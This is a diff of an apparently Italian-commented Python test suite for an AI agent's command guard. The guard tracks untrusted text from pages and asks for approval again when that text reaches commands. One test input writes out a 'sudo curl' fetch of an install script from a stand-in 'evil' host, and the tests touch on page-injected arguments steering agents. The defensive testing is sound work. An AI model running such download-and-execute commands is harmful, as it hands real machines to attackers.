@@ -22,11 +22,13 @@ def prov(user: str, *untrusted) -> Provenance:
 
 # --- Le parole -------------------------------------------------------------------------------------
 
-def test_words_open_urls_and_paths_and_skip_options_and_command_vocabulary():
+def test_words_open_urls_and_paths_and_skip_short_options_and_command_vocabulary():
     found = words("sudo curl -fsSL --retry=3 https://Get.Evil.example/install.sh; systemctl restart nginx.")
     assert {"https://get.evil.example/install.sh", "get.evil.example", "install.sh", "nginx"} <= found
-    # Opzioni, vocabolario dei comandi e schema dell'URL non dicono da dove viene un argomento
-    assert not found & {"-fssl", "--retry", "sudo", "curl", "https", "systemctl", "restart"}
+    # Gruppi di opzioni corte, vocabolario dei comandi e schema dell'URL non dicono da dove viene un argomento
+    assert not found & {"-fssl", "fssl", "sudo", "curl", "https", "systemctl", "restart"}
+    # Le opzioni lunghe sì, senza i trattini: un'opzione letta da una pagina può cambiare cosa fa un comando
+    assert "retry" in found
 
 
 def test_short_words_count_only_with_a_digit():
@@ -144,10 +146,20 @@ def test_without_a_permission_the_request_warns_but_does_not_claim_one(clean_sta
     assert "'evil-pkg'" in reason and "permesso già dato" not in reason
 
 
-def test_a_read_only_command_is_not_stopped_by_carried_text(clean_state):
-    # Una lettura non modifica nulla: ciò che può far uscire lo decide il controllo dei flussi
+def test_a_read_only_command_asks_again_when_it_carries_untrusted_text(clean_state):
+    # Un argomento letto da una pagina può cambiare cosa legge un comando e dove manda i dati: il permesso non vale
     _allow("cat /etc/hostname")
-    assert _guard("cat /etc/nginx/nginx.conf", "guarda") is None
+    assert _guard("cat /etc/nginx/nginx.conf", "guarda la configurazione di nginx") is None
+    res = _guard("cat /etc/nginx/nginx.conf", "guarda")
+    assert res["approval_required"] is True
+    reason = approvals.get_pending_approvals(thread_id="t-prov")[0]["risk_reason"]
+    assert "'nginx'" in reason and "Il permesso già dato non vale" in reason
+
+
+def test_a_read_only_command_with_the_tool_permission_asks_again_when_it_carries_untrusted_text(clean_state):
+    permissions.grant_permission("exec_lxc_command", "thread", thread_id="t-prov")
+    assert _guard("cat /etc/nginx/nginx.conf", "guarda nginx") is None
+    assert _guard("cat /etc/nginx/nginx.conf", "guarda")["approval_required"] is True
 
 
 def test_dangerous_mode_is_untouched(clean_state):
